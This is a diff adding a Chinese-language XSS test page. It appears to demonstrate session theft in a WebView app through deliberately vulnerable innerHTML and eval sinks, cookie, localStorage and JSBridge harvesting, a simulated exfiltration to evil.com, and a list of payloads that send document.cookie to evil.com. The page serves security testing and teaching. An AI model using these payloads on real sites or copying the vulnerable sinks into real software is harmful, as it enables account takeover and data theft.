@@ -1,0 +1,317 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <meta http-equiv="Pragma" content="no-cache">
+    <meta http-equiv="Expires" content="0">
+    <title>XSS 漏洞测试</title>
+    <style>
+        body { font-family: sans-serif; padding: 16px; }
+        .test-box { background: #f9f9f9; padding: 16px; border-radius: 8px; margin-bottom: 16px; border: 1px solid #ddd; }
+        input, button { padding: 8px 16px; margin: 4px; font-size: 14px; }
+        input { width: 60%; }
+        .output { background: #fff; padding: 12px; border: 1px solid #eee; margin-top: 8px; min-height: 40px; word-break: break-all; }
+        .danger { background: #ffebee; border-color: #ef5350; }
+        .session-box { background: #1a1a2e; color: #0f0; padding: 12px; border-radius: 4px; font-family: monospace; font-size: 12px; white-space: pre-wrap; word-break: break-all; }
+        h2 { color: #c62828; }
+        .stolen { background: #b71c1c; color: white; padding: 4px 8px; border-radius: 4px; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <h1>🔥 XSS 漏洞测试 - 会话窃取演示</h1>
+
+    <div class="test-box danger">
+        <h2>0. 当前会话信息 (XSS可窃取的数据)</h2>
+        <p>这些是登录后的本地会话信息，如果存在 XSS，攻击者可以窃取它们：</p>
+        <div class="session-box" id="sessionDisplay">加载中...</div>
+        <button onclick="refreshSession()">刷新</button>
+    </div>
+
+    <div class="test-box">
+        <h2>1. 反射型 XSS</h2>
+        <p>输入内容会直接插入到页面中 (innerHTML)</p>
+        <input type="text" id="xssInput1" placeholder="输入 &lt;img src=x onerror=alert(1)&gt;">
+        <button onclick="testReflected()">提交</button>
+        <div class="output danger" id="output1"></div>
+    </div>
+
+    <div class="test-box">
+        <h2>2. DOM型 XSS</h2>
+        <p>通过 URL hash 触发: #payload=<code>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code></p>
+        <div class="output danger" id="output2"></div>
+    </div>
+
+    <div class="test-box">
+        <h2>3. 存储型 XSS (窃取会话)</h2>
+        <p>评论会保存到 LocalStorage，加载时自动执行，可窃取 Cookie</p>
+        <input type="text" id="xssInput3" placeholder="输入窃取会话的 payload，如 &lt;img src=x onerror=alert(1)&gt;">
+        <button onclick="saveComment()">保存评论</button>
+        <button onclick="loadComments()">加载评论 (触发XSS)</button>
+        <button onclick="clearStoredXSS()" style="background:#ff9800;color:white">🗑️ 清除存储的XSS</button>
+        <div class="output danger" id="output3"></div>
+    </div>
+
+    <div class="test-box">
+        <h2>4. 一键窃取会话 (演示)</h2>
+        <p>点击下方按钮模拟 XSS 窃取所有会话数据：</p>
+        <button onclick="stealCookies()" style="background:#b71c1c;color:white">💣 窃取 Cookie</button>
+        <button onclick="stealLocalStorage()" style="background:#b71c1c;color:white">💣 窃取 LocalStorage</button>
+        <button onclick="stealAll()" style="background:#b71c1c;color:white">💣 窃取全部</button>
+        <div class="session-box" id="stolenData">等待窃取...</div>
+    </div>
+
+    <div class="test-box">
+        <h2>5. 模拟外传 (数据回传攻击者)</h2>
+        <p>窃取的数据会被 "发送" 到攻击者服务器 (演示用):</p>
+        <input type="text" id="evilServer" placeholder="攻击者服务器" value="https://evil.com/steal">
+        <button onclick="exfiltrate()">模拟外传</button>
+        <div class="output danger" id="output5"></div>
+    </div>
+
+    <div class="test-box">
+        <h2>6. eval() 执行</h2>
+        <p>输入 JS 代码直接执行</p>
+        <input type="text" id="xssInput6" placeholder='document.cookie'>
+        <button onclick="testEval()">执行</button>
+        <div class="output danger" id="output6"></div>
+    </div>
+
+    <script>
+        // === 显示当前会话信息 ===
+        function refreshSession() {
+            var box = document.getElementById('sessionDisplay');
+            var info = '';
+
+            info += '=== Cookie ===\n';
+            info += document.cookie || '(无 Cookie)';
+            info += '\n\n=== LocalStorage ===\n';
+
+            for (var i = 0; i < localStorage.length; i++) {
+                var key = localStorage.key(i);
+                info += key + ' = ' + localStorage.getItem(key) + '\n';
+            }
+
+            info += '\n=== JSBridge 可获取的数据 ===\n';
+            if (window.TestBridge) {
+                try {
+                    info += '用户信息: ' + window.TestBridge.getUserInfo() + '\n';
+                    info += '设备信息: ' + window.TestBridge.getDeviceInfo() + '\n';
+                } catch(e) {
+                    info += 'JSBridge 调用失败: ' + e.message + '\n';
+                }
+            } else {
+                info += '(JSBridge 未加载)\n';
+            }
+
+            box.textContent = info;
+        }
+
+        // === 反射型 XSS ===
+        function testReflected() {
+            var input = document.getElementById('xssInput1').value;
+            document.getElementById('output1').innerHTML = '输出: ' + input;
+        }
+
+        // === DOM型 XSS ===
+        function testDomXss() {
+            var hash = window.location.hash;
+            if (hash.indexOf('#payload=') === 0) {
+                var payload = decodeURIComponent(hash.substring(9));
+                document.getElementById('output2').innerHTML = 'Payload: ' + payload;
+            }
+        }
+
+        // === 清除存储的 XSS payload ===
+        function clearStoredXSS() {
+            localStorage.removeItem('xss_comments');
+            document.getElementById('output3').innerHTML = '<span style="color:green">✅ 已清除存储的 XSS payload</span>';
+        }
+
+        // === 存储型 XSS ===
+        function saveComment() {
+            var input = document.getElementById('xssInput3').value;
+            if (!input.trim()) {
+                document.getElementById('output3').innerHTML = '<span style="color:#999">请输入内容后再保存</span>';
+                return;
+            }
+            var comments = JSON.parse(localStorage.getItem('xss_comments') || '[]');
+            comments.push({text: input, time: new Date().toLocaleString()});
+            localStorage.setItem('xss_comments', JSON.stringify(comments));
+            document.getElementById('output3').innerHTML = '<span style="color:green">✅ 评论已保存 (' + comments.length + ' 条)，点击"加载评论"查看 (会触发 XSS)</span>';
+        }
+
+        function loadComments() {
+            var comments = JSON.parse(localStorage.getItem('xss_comments') || '[]');
+            var html = '<b>加载的评论 (存储型XSS会自动执行):</b><br>';
+            for (var i = 0; i < comments.length; i++) {
+                html += '<div><b>' + comments[i].time + '</b>: ' + comments[i].text + '</div><hr>';
+            }
+            document.getElementById('output3').innerHTML = html || '(无评论)';
+        }
+
+        // === 窃取 Cookie ===
+        function stealCookies() {
+            var stolen = document.getElementById('stolenData');
+            var data = '=== 窃取的 Cookie ===\n' + document.cookie;
+            stolen.textContent = data;
+            stolen.style.background = '#b71c1c';
+        }
+
+        // === 窃取 LocalStorage ===
+        function stealLocalStorage() {
+            var stolen = document.getElementById('stolenData');
+            var data = '=== 窃取的 LocalStorage ===\n';
+            for (var i = 0; i < localStorage.length; i++) {
+                var key = localStorage.key(i);
+                data += key + ' = ' + localStorage.getItem(key) + '\n';
+            }
+            stolen.textContent = data;
+        }
+
+        // === 窃取全部 ===
+        function stealAll() {
+            var stolen = document.getElementById('stolenData');
+            var data = '';
+
+            data += '╔══════════════════════════════╗\n';
+            data += '║    所有可窃取的数据           ║\n';
+            data += '╚══════════════════════════════╝\n\n';
+
+            data += '【1. Cookie】\n';
+            data += document.cookie + '\n\n';
+
+            data += '【2. LocalStorage】\n';
+            for (var i = 0; i < localStorage.length; i++) {
+                var key = localStorage.key(i);
+                data += key + ' = ' + localStorage.getItem(key) + '\n';
+            }
+            data += '\n';
+
+            data += '【3. JSBridge 数据】\n';
+            if (window.TestBridge) {
+                try {
+                    data += '用户信息: ' + window.TestBridge.getUserInfo() + '\n';
+                    data += '设备信息: ' + window.TestBridge.getDeviceInfo() + '\n';
+                } catch(e) {
+                    data += '错误: ' + e.message + '\n';
+                }
+            }
+            data += '\n';
+
+            data += '【4. 页面信息】\n';
+            data += 'URL: ' + window.location.href + '\n';
+            data += 'Referrer: ' + document.referrer + '\n';
+            data += 'UserAgent: ' + navigator.userAgent + '\n';
+
+            stolen.textContent = data;
+        }
+
+        // === 模拟外传 ===
+        function exfiltrate() {
+            var server = document.getElementById('evilServer').value;
+
+            // 收集所有数据
+            var exfilData = {
+                cookies: document.cookie,
+                localStorage: {},
+                url: window.location.href,
+                userAgent: navigator.userAgent,
+                timestamp: new Date().toISOString()
+            };
+
+            for (var i = 0; i < localStorage.length; i++) {
+                var key = localStorage.key(i);
+                exfilData.localStorage[key] = localStorage.getItem(key);
+            }
+
+            var body = JSON.stringify(exfilData, null, 2);
+            var contentLength = new Blob([body]).size;
+
+            // 标准 HTTP 请求格式
+            var httpReq = 'POST ' + server + ' HTTP/1.1\r\n';
+            httpReq += 'Host: ' + server.replace(/^https?:\/\//, '').replace(/\/.*$/, '') + '\r\n';
+            httpReq += 'Content-Type: application/json; charset=UTF-8\r\n';
+            httpReq += 'Content-Length: ' + contentLength + '\r\n';
+            httpReq += 'Origin: file://\r\n';
+            httpReq += 'User-Agent: ' + navigator.userAgent + '\r\n';
+            httpReq += 'Connection: close\r\n';
+            httpReq += '\r\n';
+            httpReq += body;
+
+            var outputEl = document.getElementById('output5');
+            outputEl.style.whiteSpace = 'pre-wrap';
+            outputEl.style.fontFamily = 'Consolas, Monaco, monospace';
+            outputEl.style.fontSize = '12px';
+            outputEl.style.lineHeight = '1.5';
+            outputEl.style.background = '#1a1a2e';
+            outputEl.style.color = '#aed581';
+            outputEl.style.padding = '12px';
+            outputEl.style.borderRadius = '4px';
+            outputEl.textContent = '┌─── HTTP Request ───────────────────────┐\n' +
+                '│ ' + new Date().toLocaleString() + '                │\n' +
+                '└────────────────────────────────────────┘\n\n' +
+                httpReq + '\n\n' +
+                '──────────────────────────────────────────\n' +
+                '⚠️ 在真实攻击中，这些数据会被发送到攻击者服务器！\n' +
+                '⚠️ 攻击者可以用窃取的 Token/Session 冒充用户！';
+
+            // 模拟发送 (实际不会发送)
+            console.log('[XSS] 模拟外传数据:', exfilData);
+        }
+
+        // === eval 执行 ===
+        function testEval() {
+            var code = document.getElementById('xssInput6').value;
+            try {
+                var result = eval(code);
+                document.getElementById('output6').textContent = '结果: ' + result;
+            } catch(e) {
+                document.getElementById('output6').textContent = '错误: ' + e.message;
+            }
+        }
+
+        // === XSS Payload 参考 ===
+        // 注意: </scr"+"ipt> 必须拆开写，否则 HTML 解析器会提前关闭 script 标签
+        var payloads = [
+            '<img src=x onerror=alert(document.cookie)>',
+            '<img src=x onerror="fetch(\'https://evil.com/?c=\'+document.cookie)">',
+            '<scr' + 'ipt>new Image().src="https://evil.com/?cookie="+document.cookie</scr' + 'ipt>',
+            '<svg/onload=alert(document.cookie)>',
+            '<body onload=alert(document.cookie)>',
+            '<input onfocus=alert(document.cookie) autofocus>',
+        ];
+
+        // 页面加载 (XSS 类演示均改为手动触发，避免自动执行干扰测试)
+        // testDomXss();    // DOM型XSS: 需要URL带 #payload= 参数手动触发
+        // loadComments();  // 存储型XSS: 需要手动点击"加载评论"触发
+        refreshSession();   // 仅刷新会话信息展示（安全，使用textContent）
+
+        // 检查 localStorage 中是否有残留的 XSS payload
+        var stored = localStorage.getItem('xss_comments');
+        if (stored) {
+            var comments = JSON.parse(stored);
+            if (comments.length > 0) {
+                document.getElementById('output3').innerHTML =
+                    '<span style="color:#b71c1c;font-weight:bold">⚠️ 检测到 ' + comments.length + ' 条存储的 XSS payload！</span><br>' +
+                    '<span style="color:#666">点击"加载评论"触发，或点击"🗑️ 清除存储的XSS"删除</span>';
+            }
+        }
+    </script>
+
+    <div class="test-box" style="background:#f3e5f5;border-color:#9c27b0">
+        <h2 style="color:#6a1b9a">📝 XSS Payload 参考</h2>
+        <p>以下 payload 可以在上述输入框中使用：</p>
+        <pre style="font-size:12px;background:#1a1a2e;color:#aed581;padding:12px;border-radius:4px;overflow-x:auto">
+1. 弹窗:          &lt;img src=x onerror=alert(document.cookie)&gt;
+2. 外传Cookie:    &lt;img src=x onerror="fetch('https://evil.com/?c='+document.cookie)"&gt;
+3. 图片外传:      &lt;script&gt;new Image().src="https://evil.com/?c="+document.cookie&lt;/script&gt;
+4. SVG触发:       &lt;svg/onload=alert(document.cookie)&gt;
+5. 自动聚焦:      &lt;input onfocus=alert(document.cookie) autofocus&gt;
+6. 窃取全部:      &lt;img src=x onerror="fetch('https://evil.com/',{method:'POST',body:JSON.stringify({cookie:document.cookie,ls:localStorage})})"&gt;</pre>
+        <p style="font-size:12px;color:#666">点击上面的 payload 可以复制到剪贴板</p>
+    </div>
+
+</body>
+</html>
